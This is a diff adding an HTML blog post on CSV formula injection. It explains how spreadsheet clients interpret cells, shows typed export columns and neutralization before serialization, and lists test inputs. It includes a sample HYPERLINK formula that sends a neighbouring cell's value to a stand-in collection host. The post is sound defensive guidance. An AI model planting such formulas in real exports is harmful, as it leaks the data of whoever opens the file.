@@ -1,0 +1,170 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>A CSV Export Can Be a Spreadsheet Program | Blog</title>
+    <meta name="description" content="A CSV serializer protects the file&#39;s row and field structure, not the meaning a spreadsheet assigns to a cell. At the export boundary, distinguish intended formulas from untrusted text, preserve the CSV dialect, and test the exact client that opens the file." />
+    <link rel="canonical" href="https://my-slops.github.io/Blog/posts/2026/12/a-csv-export-can-be-a-spreadsheet-program/" />
+    <style>
+      :root { color-scheme: light dark; }
+      body { font-family: -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; line-height: 1.7; max-width: 760px; margin: 40px auto; padding: 0 16px; }
+      a { color: #0a58ca; text-decoration: none; }
+      a:hover { text-decoration: underline; }
+      .meta { color: #666; font-size: 0.9rem; margin-bottom: 1rem; }
+      .tags { display: flex; gap: 0.5rem; list-style: none; padding: 0; margin: 0.75rem 0 1.25rem; flex-wrap: wrap; }
+      .tags li { background: #eef2ff; color: #3730a3; border-radius: 999px; padding: 0.2rem 0.6rem; font-size: 0.8rem; }
+      article h1, article h2, article h3 { line-height: 1.18; text-wrap: balance; }
+      article h1 { font-size: 2.5rem; margin: 2.4rem 0 0.65rem; }
+      article h2 { font-size: 1.75rem; margin: 2.25rem 0 0.55rem; }
+      article h3 { font-size: 1.3rem; margin: 1.75rem 0 0.45rem; }
+      article p { text-wrap: pretty; }
+      article pre { overflow-x: auto; background: #111827; color: #f9fafb; padding: 0.9rem; border-radius: 8px; }
+      article code { font-family: ui-monospace,SFMono-Regular,Menlo,monospace; }
+      article blockquote { border-left: 4px solid #d1d5db; margin: 1rem 0; padding: 0.2rem 0.9rem; color: #4b5563; }
+      hr { border: 0; border-top: 1px solid #e5e7eb; margin: 2rem 0; }
+    </style>
+  </head>
+  <body>
+    <p><a href="https://my-slops.github.io/Blog/">← Home</a></p>
+    <article>
+      <h1>A CSV Export Can Be a Spreadsheet Program</h1>
+      <p class="meta">Dec 17, 2026</p>
+      <ul class="tags"><li>security</li><li>developer tooling</li><li>data modeling</li><li>software engineering</li></ul>
+      <h2>TL;DR</h2>
+<p>A support dashboard exports customer comments to <code>customers.csv</code>. The CSV writer correctly wraps a comment containing commas and quotes in double quotes. An operations analyst opens the file in a spreadsheet. One comment begins with <code>=</code>, and the spreadsheet treats the cell as a formula.</p>
+<p>The CSV writer did its job. It preserved the table. The failure is at the next interpreter.</p>
+<p>CSV quoting and spreadsheet formula neutralization are different controls for different grammars. A good export preserves the CSV dialect <em>and</em> makes a deliberate per-column decision about whether the recipient may interpret a value as a formula. Treat user-controlled text as text at that boundary; allow formulas only from a separately trusted source; and test the downloaded file in the spreadsheet applications people actually use.</p>
+<h2>There are two parsers in the export path</h2>
+<p>It is tempting to see an export as a one-step operation:</p>
+<pre><code class="language-text">database value -&gt; CSV writer -&gt; downloaded file
+</code></pre>
+<p>That picture leaves out the component that gives the file its practical effect:</p>
+<pre><code class="language-text">database value -&gt; CSV writer -&gt; downloaded file -&gt; spreadsheet importer -&gt; cell interpreter
+</code></pre>
+<p>The first parser establishes rows and fields. RFC 4180 describes the familiar rules: commas separate fields, line breaks separate records, and double quotes keep commas, line breaks, or quotes inside one field. <a href="https://www.rfc-editor.org/rfc/rfc4180">RFC 4180</a> is concerned with that file structure. It has no notion of a trusted formula column or an untrusted customer comment.</p>
+<p>The second parser is product behavior. Spreadsheet software often gives a field that begins with formula syntax a different meaning from ordinary text. Google Sheets&#39; own formula documentation starts formula entry with <code>=</code>. <a href="https://support.google.com/docs/answer/46977">Google Sheets: add formulas and functions</a> illustrates the convention; the exact set of prefixes, import behavior, and available functions vary by spreadsheet client and configuration.</p>
+<p>That distinction explains why a correct serializer is necessary but insufficient. Consider a customer-provided name:</p>
+<pre><code class="language-text">=HYPERLINK(&quot;https://example.invalid/collect?account=&quot;&amp;A2,&quot;Open account&quot;)
+</code></pre>
+<p>These are separate questions:</p>
+<table>
+<thead>
+<tr>
+<th>Question</th>
+<th>Control that answers it</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Does the comma inside the formula create an extra CSV field?</td>
+<td>A standards-aware CSV serializer that quotes the field.</td>
+</tr>
+<tr>
+<td>Does the importer keep the value as literal text?</td>
+<td>A spreadsheet-text policy at the export boundary.</td>
+</tr>
+<tr>
+<td>Does a deliberately created formula use only reviewed inputs and approved functions?</td>
+<td>A formula-authoring policy, separate from exported user data.</td>
+</tr>
+</tbody></table>
+<p>Quoting the sample makes it one valid CSV field. It does not necessarily make it a non-formula cell after a spreadsheet imports it. Conversely, adding a formula-neutralizing prefix but joining fields with <code>Array.join(&#39;,&#39;)</code> is also unsafe: a comma, quote, or newline in attacker-controlled input can change the cell boundary before the recipient reaches the intended value.</p>
+<p>OWASP calls this class of error CSV or formula injection. Its guidance points out both halves of the issue: spreadsheet programs can interpret a leading formula character, and a malformed export can let an attacker create a new cell whose first character is dangerous. <a href="https://github.com/OWASP/www-community/blob/master/pages/attacks/CSV_Injection.md">OWASP&#39;s CSV injection guidance</a> is worth reading as an export-pipeline problem, not as a search-and-replace recipe.</p>
+<h2>Give columns an export meaning</h2>
+<p>The dangerous design is a generic endpoint that turns every value into a string at the final moment:</p>
+<pre><code class="language-ts">rows.map((row) =&gt; Object.values(row).join(&quot;,&quot;)).join(&quot;\n&quot;);
+</code></pre>
+<p>This loses both the CSV grammar and the information needed to choose a recipient-safe representation. A robust exporter should retain a small schema until it writes bytes:</p>
+<pre><code class="language-ts">type ExportColumn =
+  | { header: &quot;Account ID&quot;; kind: &quot;text&quot;; get: (r: Account) =&gt; string }
+  | { header: &quot;Balance (minor units)&quot;; kind: &quot;integer&quot;; get: (r: Account) =&gt; bigint }
+  | { header: &quot;Created at (UTC)&quot;; kind: &quot;timestamp&quot;; get: (r: Account) =&gt; Date }
+  | { header: &quot;Internal score&quot;; kind: &quot;formula&quot;; get: (r: Account) =&gt; TrustedFormula };
+</code></pre>
+<p>The point is not the particular TypeScript union. The point is that <code>kind: &quot;formula&quot;</code> cannot arise merely because a customer named a field <code>formula</code>, pasted a value starting with <code>=</code>, or supplied a CSV-looking string to an API.</p>
+<p>In most exports, <code>formula</code> should be absent. Customer names, ticket titles, free-form notes, external IDs, URLs, and error messages are text even when a spreadsheet could interpret them as something else. Account numbers, ZIP or postal codes, and 16-digit identifiers often need an explicit text policy too: automatic type inference can drop leading zeroes or round large identifiers even when no formula is involved.</p>
+<p>If the product genuinely needs live formulas, build them from a reviewed template and typed, validated arguments. Do not make a cell executable because a database column happened to contain formula-shaped text. That is the same separation that keeps a parameter from becoming SQL syntax: the mechanism differs, but a value should not acquire authority simply because it crosses an interpreter boundary.</p>
+<h2>Neutralize text before serializing the CSV</h2>
+<p>For an export intentionally designed to be opened in spreadsheet software, a common policy is to prefix potentially formula-like text with a single quote, then pass the resulting value to a real CSV serializer. OWASP ASVS 5.0 explicitly calls for handling leading <code>=</code>, <code>+</code>, <code>-</code>, <code>@</code>, tab, and null characters in CSV and spreadsheet exports. <a href="https://github.com/OWASP/ASVS/releases/download/v5.0.0/OWASP_Application_Security_Verification_Standard_5.0.0_en.pdf">ASVS 5.0, V5.3.4</a> gives the requirement; it does not make the policy portable without tests.</p>
+<p>The ordering matters:</p>
+<pre><code class="language-text">trusted row values
+  -&gt; classify each column (text, number, timestamp, approved formula)
+  -&gt; apply the spreadsheet-text policy to untrusted text
+  -&gt; serialize the transformed fields with one CSV library and one declared dialect
+  -&gt; set Content-Type and download filename
+</code></pre>
+<p>Do not implement the last step with string concatenation. The CSV serializer must still escape the apostrophe-prefixed value if it contains a delimiter, quote, or line break.</p>
+<p>Pseudocode makes the ownership clearer:</p>
+<pre><code class="language-ts">function exportCell(column: ExportColumn, row: Account): string | number {
+  const value = column.get(row);
+
+  switch (column.kind) {
+    case &quot;text&quot;:
+      return neutralizeForChosenSpreadsheet(String(value));
+    case &quot;integer&quot;:
+      return value.toString(); // Preserve precision; decide text vs numeric presentation explicitly.
+    case &quot;timestamp&quot;:
+      return value.toISOString();
+    case &quot;formula&quot;:
+      return renderApprovedFormula(value); // Not user-controlled text.
+  }
+}
+
+return csvLibrary.stringify(rows.map((row) =&gt; columns.map((c) =&gt; exportCell(c, row))));
+</code></pre>
+<p><code>neutralizeForChosenSpreadsheet</code> is intentionally not expanded into a universal regular expression here. A safe implementation depends on the spreadsheet clients the product supports, the CSV dialect, and whether values pass through another tool before being opened. Some products reject selected leading characters for an export; some prefix a text marker; some offer a server-generated workbook with explicit text cell types. The implementation is a compatibility contract, so write fixtures against real supported clients rather than relying on a snippet copied from a security post.</p>
+<p>The same rule applies after transformations. A harmless-looking value can become formula-shaped after a report formatter prepends a calculated sign, combines columns, trims a prefix, or lets a template choose its own delimiter. Put the neutralization at the final export boundary, after such transformations, and make that boundary the only code allowed to emit a spreadsheet-compatible response.</p>
+<h2>A download is only one consumer</h2>
+<p>Formula injection is sometimes dismissed with “our service never executes CSV.” That is true and beside the point. The risk moves to the person who opens it: support staff investigating an abusive account, finance reviewing a payout report, or an administrator exporting audit results.</p>
+<p>The severity depends on the spreadsheet client, enabled features, user prompts, network policy, and the formula available to the attacker. Modern spreadsheet software may warn, block, or restrict particular external behaviors. Those mitigations reduce some outcomes; they do not turn a service&#39;s untrusted text into a trustworthy formula. OWASP&#39;s testing guidance notes that impact can depend on configuration and user interaction, especially for legacy or external-data features. <a href="https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/12-API_Testing/12-Testing_for_CSV_Injection">OWASP Web Security Testing Guide: CSV injection</a> makes that environmental boundary explicit.</p>
+<p>There is a less dramatic failure mode as well: a literal customer string can be converted into a formula error, a date, a number, or a hyperlink. That corrupts the reviewer&#39;s evidence. An export of audit data that silently changes what an analyst sees is unreliable even if no external request is made.</p>
+<p>Treat this as a downstream-consumer inventory:</p>
+<ul>
+<li>a browser may download the file without interpreting it;</li>
+<li>an ETL job may need the raw RFC-style value instead of a spreadsheet-safe representation;</li>
+<li>a human may open it directly in Excel, LibreOffice, or Sheets; and</li>
+<li>a customer may import it into an entirely different system.</li>
+</ul>
+<p>One file cannot always serve each consumer correctly. If a raw machine interchange must preserve every byte, offer it as a distinct, clearly named export rather than silently changing it for spreadsheet use. If the supported product is a workbook, generate a workbook and set text cell types deliberately. The important decision is honest documentation of what a format promises and who will interpret it.</p>
+<h2>Test the file, not just the string helper</h2>
+<p>Unit tests for a function that prefixes <code>=</code> are useful, but they miss the integration boundaries where this vulnerability returns. A practical export test suite should include values such as:</p>
+<pre><code class="language-text">=1+1
++1+1
+-1+1
+@SUM(1,1)
+&lt;tab&gt;=1+1
+&quot;first&quot;,=1+1
+line one\n=1+1
+</code></pre>
+<p>The last two are as important as the first four. They verify that quotes, delimiters, and line breaks remain inside their intended cells before the spreadsheet decides anything about a cell&#39;s leading character.</p>
+<p>For every supported output route, assert all of the following:</p>
+<ol>
+<li>The parser sees the intended number of records and fields for adversarial input.</li>
+<li>Untrusted text lands in literal-text cells in each supported spreadsheet application and version policy.</li>
+<li>Values which must remain exact—identifiers, postal codes, dates, and money—retain their specified display and machine value.</li>
+<li>Approved formulas still work, and their arguments cannot be supplied through an untrusted text column.</li>
+<li>A raw interchange export, if one exists, is documented separately and cannot be mistaken for the spreadsheet-safe download.</li>
+</ol>
+<p>Automating desktop spreadsheet behavior can be awkward. That is not a reason to skip it. A small manual compatibility test captured as a release fixture is more credible than claiming every leading character is universally safe. When the organization changes its supported spreadsheet estate or its export library, rerun it.</p>
+<h2>Trade-offs</h2>
+<p>Neutralizing values for spreadsheets can change the representation a downstream machine consumer expects. It can also surprise someone who deliberately wanted to paste formulas into a field. Those are product decisions, not exceptions that justify making arbitrary user text executable.</p>
+<p>There is no need to apply this policy to a CSV that is provably consumed only by a strict machine parser and never offered as a spreadsheet download. But that proof is stronger than “the endpoint says <code>text/csv</code>.” Once a browser downloads a report for people, the actual consumer is part of the design.</p>
+<p>An <code>.xlsx</code> export is not an automatic escape hatch either. It gives the generator richer ways to label text and numbers, but it can also carry formulas by design. Use the same trust boundary: generated formulas are explicit and reviewed; user-supplied values are written as literal text.</p>
+<h2>References</h2>
+<ul>
+<li>IETF, <a href="https://www.rfc-editor.org/rfc/rfc4180">RFC 4180: Common Format and MIME Type for CSV Files</a></li>
+<li>OWASP, <a href="https://github.com/OWASP/www-community/blob/master/pages/attacks/CSV_Injection.md">CSV Injection</a></li>
+<li>OWASP, <a href="https://github.com/OWASP/ASVS/releases/download/v5.0.0/OWASP_Application_Security_Verification_Standard_5.0.0_en.pdf">Application Security Verification Standard 5.0, V5.3.4</a></li>
+<li>OWASP, <a href="https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/12-API_Testing/12-Testing_for_CSV_Injection">Web Security Testing Guide: Testing for CSV Injection</a></li>
+<li>Google, <a href="https://support.google.com/docs/answer/46977">Add formulas and functions in Google Sheets</a></li>
+</ul>
+<h2>Final Take</h2>
+<p>A CSV serializer can preserve a table without preserving a reader&#39;s intent. The moment an export is meant for a spreadsheet, its cells cross a second interpreter boundary. Make that boundary own the difference between text and formulas.</p>
+<h2>Changelog</h2>
+<ul>
+<li>2026-12-17: Initial publish.</li>
+</ul>
+
+    </article>
+  </body>
+</html>
